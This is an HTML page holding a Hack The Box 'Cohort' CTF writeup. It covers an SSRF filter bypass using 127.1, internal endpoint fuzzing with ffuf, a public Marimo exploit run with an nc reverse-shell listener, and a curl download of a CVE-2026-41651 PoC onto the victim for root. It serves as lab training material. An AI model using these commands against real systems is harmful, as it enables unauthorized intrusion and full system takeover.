@@ -1,0 +1,156 @@
+<!DOCTYPE html>
+<html lang="en" class="dark scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>HTB: Cohort — Writeup | 0xOGH</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet" />
+
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+            mono: ['JetBrains Mono', 'monospace']
+          }
+        }
+      }
+    };
+  </script>
+
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/styles/atom-one-dark.min.css" />
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+
+  <link rel="stylesheet" href="../assets/css/style.css" />
+</head>
+<body class="antialiased selection:bg-emerald-500/30 selection:text-emerald-200 min-h-screen flex flex-col">
+
+  <!-- Image Lightbox Modal -->
+  <div id="image-lightbox" onclick="closeLightbox()" class="fixed inset-0 z-50 hidden bg-black/90 backdrop-blur-sm flex items-center justify-center p-4 cursor-zoom-out">
+    <img id="lightbox-img" src="" alt="Screenshot" class="max-w-full max-h-[92vh] rounded-xl border border-slate-700 shadow-2xl" />
+  </div>
+
+  <!-- Navigation Header -->
+  <header class="sticky top-0 z-40 border-b border-slate-800/80 bg-[#090d16]/85 backdrop-blur-md">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+      <div class="flex items-center justify-between h-16">
+        <a href="../index.html" class="flex items-center gap-2.5 group">
+          <div class="w-9 h-9 rounded-lg bg-emerald-500/10 border border-emerald-500/30 flex items-center justify-center text-emerald-400 font-mono font-bold group-hover:bg-emerald-500/20 transition">
+            &gt;_
+          </div>
+          <div>
+            <span class="font-mono font-bold text-slate-100 tracking-tight text-base sm:text-lg">0xOGH</span>
+            <span class="hidden md:inline-block text-xs font-mono text-emerald-400 ml-2 px-2 py-0.5 rounded-full bg-emerald-500/10 border border-emerald-500/20">
+              root@0xOGH:~#
+            </span>
+          </div>
+        </a>
+
+        <nav class="hidden md:flex items-center gap-6 text-sm font-medium text-slate-300">
+          <a href="../index.html#skills" class="hover:text-emerald-400 transition">Skills &amp; Arsenal</a>
+          <a href="../writeups.html" class="text-emerald-400 font-semibold transition flex items-center gap-1.5">
+            Writeups
+            <span id="nav-writeup-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-emerald-500/15 text-emerald-400 border border-emerald-500/30 rounded-md">0</span>
+          </a>
+          <a href="../index.html#blog" class="hover:text-cyan-400 transition flex items-center gap-1.5">
+            Blog &amp; Research
+            <span id="nav-blog-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-slate-800 text-cyan-400 rounded-md">0</span>
+          </a>
+          <a href="../index.html#contact" class="hover:text-emerald-400 transition">Contact</a>
+        </nav>
+
+        <button id="mobile-menu-btn" onclick="toggleMobileMenu()" class="md:hidden p-2 rounded-lg text-slate-300 hover:bg-slate-800 border border-slate-800" aria-label="Toggle Menu">
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"/></svg>
+        </button>
+      </div>
+
+      <div id="mobile-menu" class="hidden md:hidden pb-4 pt-2 border-t border-slate-800/80 space-y-2">
+        <a href="../index.html#skills" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Skills &amp; Arsenal</a>
+        <a href="../writeups.html" class="block px-3 py-2 rounded-lg text-sm text-emerald-400 font-semibold bg-slate-900">CTF &amp; Lab Writeups</a>
+        <a href="../index.html#blog" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Security Blog</a>
+        <a href="../index.html#contact" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Contact &amp; Socials</a>
+      </div>
+    </div>
+  </header>
+
+  <main class="flex-1 py-10 sm:py-14">
+    <div class="max-w-4xl mx-auto px-4 sm:px-6 lg:px-8">
+
+      <div class="mb-6 flex items-center justify-between">
+        <a href="../writeups.html" class="inline-flex items-center gap-2 text-xs font-mono text-slate-400 hover:text-emerald-400 transition">
+          <span>&larr; Back to All Writeups</span>
+        </a>
+        <span class="text-xs font-mono text-slate-500">Click any screenshot to zoom</span>
+      </div>
+
+      <article class="rounded-2xl bg-[#0f172a]/90 border border-slate-800 shadow-2xl overflow-hidden">
+        <div class="px-6 sm:px-10 pt-8 pb-6 border-b border-slate-800/80 bg-slate-900/40">
+          <div class="flex flex-wrap items-center gap-2.5 mb-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-lime-500/10 text-lime-400 border border-lime-500/30">
+              Hack The Box
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-slate-800 text-amber-400">
+              ● Medium
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-cyan-400 border border-slate-800">
+              Linux
+            </span>
+          </div>
+
+          <h1 class="text-2xl sm:text-4xl font-extrabold text-white leading-tight">
+            Cohort &ndash; (HackTheBox)
+          </h1>
+
+          <div class="flex flex-wrap items-center gap-3 mt-4 text-xs font-mono text-slate-400">
+            <span>2026-12-04</span>
+            <span>•</span>
+            <span>6 min read</span>
+            <span>•</span>
+            <span>Author: 0xOGH</span>
+          </div>
+
+          <div class="flex flex-wrap gap-2 mt-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Linux</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#SSRF</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#CVE-2026-41651</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Pack2TheRoot</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#PrivEsc</span>
+          </div>
+        </div>
+
+        <div id="article-content" class="px-6 sm:px-10 py-8 markdown-body">
+<figure id="42ca9aee-de73-804b-9c1d-fa5f7c0da1e9" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/0*Mad3GPGAafnI_hnb.png" dir="ltr"><img src="https://miro.medium.com/v2/resize:fit:742/0*Mad3GPGAafnI_hnb.png"/></figure><p id="42ca9aee-de73-804f-812d-d5cf1b97e010" class="" dir="auto">Hello again! Welcome to another machine walkthrough.</p><p id="42ca9aee-de73-8018-8286-c58e9618fdfb" class="" dir="auto">In this walkthrough, we’ll go through the enumeration process, identify potential vulnerabilities, and see how we can exploit them to gain access and eventually achieve privilege escalation.</p><p id="42ca9aee-de73-8084-a890-f84a154f5242" class="" dir="auto">We won’t talk much this time, so let’s get straight to it!</p><p id="42ca9aee-de73-8048-aefc-f6c0ce1c2653" class="" dir="auto">Let’s start by running an Nmap scan to identify the open ports and the services running on the target machine.</p><pre id="42ca9aee-de73-80d5-9a07-c61f79d174ab" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">nmap -sC -sV -Pn &lt;machine-ip&gt;</code></pre><p id="42ca9aee-de73-80e7-ad84-dcd5e5b22916" class="" dir="auto">Press enter or click to view image in full sizenmap scan</p><figure id="42ca9aee-de73-8047-b7e1-f7f7bb2478f3" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*Psm4NPHdpgrA18rtpuyRpw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*Psm4NPHdpgrA18rtpuyRpw.png"/><figcaption>nmap scan</figcaption></figure><p id="42ca9aee-de73-802a-9fb4-ede596b130b0" class="" dir="auto">I found only SSH and web services running on ports 80 and 443. I added the target IP and its domain name to the <code>/etc/hosts</code> file so I could access the website using its domain name.</p><p id="42ca9aee-de73-8033-8db7-f6ccb465ce5c" class="" dir="auto">Press enter or click to view image in full sizehosts file</p><figure id="42ca9aee-de73-802d-bff2-f2af22e9561a" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*3HmSLbvzVfUP-bk9LVWXqQ.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*3HmSLbvzVfUP-bk9LVWXqQ.png"/><figcaption>hosts file</figcaption></figure><p id="42ca9aee-de73-805d-a64e-e4cf8a6c2889" class="" dir="auto">I found an input field that accepts a URL to scan and generate a report, but it refuses requests targeting <code>localhost</code>.</p><p id="42ca9aee-de73-8040-9145-e0c284ee0174" class="" dir="auto">Press enter or click to view image in full sizecohort website</p><figure id="42ca9aee-de73-8025-a2bd-cb7dbe2afe84" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*GzQjYu20mS905RncC3ib_Q.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*GzQjYu20mS905RncC3ib_Q.png"/><figcaption>cohort website</figcaption></figure><p id="42ca9aee-de73-8055-aa7a-fa5ad4dd46a1" class="" dir="auto">Press enter or click to view image in full sizescan url</p><figure id="42ca9aee-de73-80c9-8dc7-f7b904a6047a" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*ZMspOZ91dlMo_pPKdc1h7Q.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*ZMspOZ91dlMo_pPKdc1h7Q.png"/><figcaption>scan url</figcaption></figure><p id="42ca9aee-de73-8094-99e4-d2636f8d4355" class="" dir="auto">This functionality might be vulnerable to Server-Side Request Forgery (SSRF), so I decided to investigate it further.</p><p id="42ca9aee-de73-807c-bc62-dfbff2b7d3b5" class="" dir="auto">I tried bypassing the restriction by changing the URL from <code>127.0.0.1</code> to <code>127.1</code>, which is another representation of the loopback address.</p><p id="42ca9aee-de73-803f-996f-c84b87cf441e" class="" dir="auto">Press enter or click to view image in full sizeburpsuite</p><figure id="42ca9aee-de73-80da-9441-e04d4198da38" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*PnKm3k-G-oiqRFt_R79mfA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*PnKm3k-G-oiqRFt_R79mfA.png"/><figcaption>burpsuite</figcaption></figure><p id="42ca9aee-de73-8017-a691-fc2c11e6762b" class="" dir="auto">It worked! I successfully bypassed the restriction, so I’ll use <code>ffuf</code> to enumerate internal directories and discover potentially interesting endpoints.</p><pre id="42ca9aee-de73-80c1-a659-ee33d510c6e9" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">ffuf -u https://cohort.htb/api/validate -X POST &quot;Content-Type:application/json&quot; -d {&quot;url&quot;:&quot;http://127.1/FUZZ&quot;,&quot;format&quot;:&quot;csv&quot;} -w /usr/share/seclists/Discovery/Web-Content/common.txt -fs 1077 -s</code></pre><figure id="42ca9aee-de73-8010-a237-f71f3d988a6f" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*58hwwWWuYxMWT-GzON--uQ.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*58hwwWWuYxMWT-GzON--uQ.png"/></figure><p id="42ca9aee-de73-800e-81e7-c95b7b4db214" class="" dir="auto">I got several results, so I tested them one by one until I found something interesting in the <code>/status</code> directory.</p><p id="42ca9aee-de73-804d-b5c4-e216f54c8f29" class="" dir="auto">Press enter or click to view image in full sizestatus directory</p><figure id="42ca9aee-de73-8046-bbc6-d3682ca07d7a" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*_yeChHtk-X4AqNeRXzNQXA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*_yeChHtk-X4AqNeRXzNQXA.png"/><figcaption>status directory</figcaption></figure><p id="42ca9aee-de73-80ad-9827-eeeeb5ac813d" class="" dir="auto">The response revealed an internal subdomain named <code>marimo</code>. I added it to the <code>/etc/hosts</code> file and then accessed it through my browser.</p><p id="42ca9aee-de73-8046-9f22-fde8bebd63d7" class="" dir="auto">Press enter or click to view image in full sizeburpsuite rendered page</p><figure id="42ca9aee-de73-801a-9367-effa682f92d7" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*I328ioYp0R3jBWt36zfYaw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*I328ioYp0R3jBWt36zfYaw.png"/><figcaption>burpsuite rendered page</figcaption></figure><p id="42ca9aee-de73-803f-9ade-de3bde393c41" class="" dir="auto">I discovered a known vulnerability affecting this version of Marimo and found a corresponding exploit on Exploit-DB.</p><blockquote id="42ca9aee-de73-80c3-b16c-f008893b15c6" class="" dir="auto"><em><a href="https://www.exploit-db.com/exploits/52673">https://www.exploit-db.com/exploits/52673</a></em></blockquote><pre id="42ca9aee-de73-8012-8de9-f2fe1772d2b4" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">python3 52673.py -u https://nb-1be3782a8afd3ad5.cohort.htb --lhost &lt;your-ip&gt; --lport &lt;your-port&gt;</code></pre><pre id="42ca9aee-de73-8068-9242-fd4f225cd7fd" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">###listen port ###
+nc -nlvp &lt;your-port&gt;</code></pre><figure id="42ca9aee-de73-80ab-bfbb-f54142b92cf8" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*c-6vE_3_GPkE1iTeGXdlkg.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*c-6vE_3_GPkE1iTeGXdlkg.png"/></figure><p id="42ca9aee-de73-8024-b536-dc5cbd5e2ce7" class="" dir="auto">After running the exploit script, I successfully obtained a shell as the <code>marimo</code> user.</p><p id="42ca9aee-de73-80d9-a232-c60dd407f32a" class="" dir="auto">After gaining access, I located and read the user flag.</p><p id="42ca9aee-de73-8059-842f-eaa24b96f9cb" class="" dir="auto">Press enter or click to view image in full sizeuser flag</p><figure id="42ca9aee-de73-80e7-98ae-dd01bd049126" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*YhYU8e6NQKajpTfvOa3n_g.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*YhYU8e6NQKajpTfvOa3n_g.png"/><figcaption>user flag</figcaption></figure><p id="42ca9aee-de73-80d6-8063-ea9defe93e9d" class="" dir="auto">Now, let’s upload LinPEAS to the target machine and run it to enumerate the system for potential privilege escalation paths.</p><p id="42ca9aee-de73-80fa-ba8c-ec9c1f5146ed" class="" dir="auto">Press enter or click to view image in full sizelinpeas</p><figure id="42ca9aee-de73-8077-849d-d022db5bc5cc" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*EQuzI6JQlbo8RoyhsKCDVw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*EQuzI6JQlbo8RoyhsKCDVw.png"/><figcaption>linpeas</figcaption></figure><p id="42ca9aee-de73-8004-9258-c27ea7064474" class="" dir="auto">After reviewing the LinPEAS results, I found an interesting CVE related to Pack2TheRoot, which could potentially provide a privilege escalation path.</p><p id="42ca9aee-de73-8017-acf6-d332f3bea27c" class="" dir="auto">Press enter or click to view image in full sizepack2theroot cve</p><figure id="42ca9aee-de73-8088-b9ed-d208d12fb9b1" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*ERkLLPwZ3TTrv8yyf4xZdA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*ERkLLPwZ3TTrv8yyf4xZdA.png"/><figcaption>pack2theroot cve</figcaption></figure><p id="42ca9aee-de73-80f5-812e-d0f16825bf36" class="" dir="auto">I found a PoC script for this CVE and uploaded it to the target machine to prepare for exploitation.</p><blockquote id="42ca9aee-de73-80a1-b032-d76f79089f80" class="" dir="auto"><em><a href="https://github.com/ashrafzaryouh/CVE-2026-41651">https://github.com/ashrafzaryouh/CVE-2026-41651</a></em></blockquote><pre id="42ca9aee-de73-803a-8c84-df246695a118" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">###on your machine ###
+sudo python3 -m http.server 6666</code></pre><figure id="42ca9aee-de73-8066-85b5-c529f607059f" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*u459ljTdXWtDb3MIZUUOTQ.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*u459ljTdXWtDb3MIZUUOTQ.png"/></figure><pre id="42ca9aee-de73-80c9-98e8-d9234d1f2f15" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">###On the victim machine###
+curl http://&lt;your-ip&gt;:&lt;your-port&gt;/CVE-2026-41651.py -o ex.py</code></pre><figure id="42ca9aee-de73-80cc-a899-df2fd2459978" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*YbeMlAPxB3DL3u0FlCnqcw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*YbeMlAPxB3DL3u0FlCnqcw.png"/></figure><p id="42ca9aee-de73-8093-8b12-c0278f4b91c7" class="" dir="auto">After running the exploit, my effective user ID (EUID) changed to <code>root give</code> me with root-level privileges.</p><p id="42ca9aee-de73-805f-ab93-e49fc8bd3c2e" class="" dir="auto">Press enter or click to view image in full sizeexploit CVE</p><figure id="42ca9aee-de73-8064-a3ba-e240f13f6f2f" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*syKfsjmCGJilsII9uTgMCw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*syKfsjmCGJilsII9uTgMCw.png"/><figcaption>exploit CVE</figcaption></figure><p id="42ca9aee-de73-80ff-9c02-d6ce816e273c" class="" dir="auto">Now that I have root privileges, I can access the <code>/root</code> directory and retrieve the root flag.</p><p id="42ca9aee-de73-801a-be4d-c4f6607da4e0" class="" dir="auto">Press enter or click to view image in full sizeroot flag</p><figure id="42ca9aee-de73-80b8-b0ef-c7947f5878a7" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*aVVtDY_ike1Qk3T67ZEpCA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*aVVtDY_ike1Qk3T67ZEpCA.png"/><figcaption>root flag</figcaption></figure><figure id="42ca9aee-de73-80db-a273-ebcdb60bfc1a" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:509/1*h7qYB1d_cnLj1bNV8TIaEA.gif" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:509/1*h7qYB1d_cnLj1bNV8TIaEA.gif"/></figure><p id="42ca9aee-de73-808e-b94b-f1900d20325d" class="" dir="auto">That’s it! We successfully exploited an SSRF vulnerability to discover an internal Marimo subdomain, gained initial access through a known CVE, and escalated our privileges using a Pack2TheRoot vulnerability.</p><p id="42ca9aee-de73-806d-8978-fe39588c84cb" class="" dir="auto">Thanks for following along! See you in the next episode.</p><p id="42ca9aee-de73-80ab-906a-c539905ad56e" class="" dir="auto">If you have any comments, feedback, or suggestions, please feel free to share them. I’m always happy to learn and improve!</p>
+        </div>
+      </article>
+
+      <div class="mt-8 flex items-center justify-between">
+        <a href="../writeups.html" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-emerald-500/50 hover:text-emerald-400 transition">
+          &larr; All Writeups
+        </a>
+        <a href="#top" onclick="window.scrollTo({top:0,behavior:'smooth'});return false;" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-cyan-500/50 hover:text-cyan-400 transition">
+          &uarr; Back to Top
+        </a>
+      </div>
+    </div>
+  </main>
+
+  <footer class="border-t border-slate-800/80 py-8 bg-[#070a11]">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 flex flex-col sm:flex-row items-center justify-between gap-4 text-xs text-slate-500 font-mono">
+      <div>&copy; <span id="year"></span> 0xOGH. Built for Offensive Security &amp; Research.</div>
+      <a href="../writeups.html" class="hover:text-emerald-400 transition">Writeups Archive</a>
+    </div>
+  </footer>
+
+  <script src="../assets/js/data.js"></script>
+  <script src="../assets/js/main.js"></script>
+</body>
+</html>
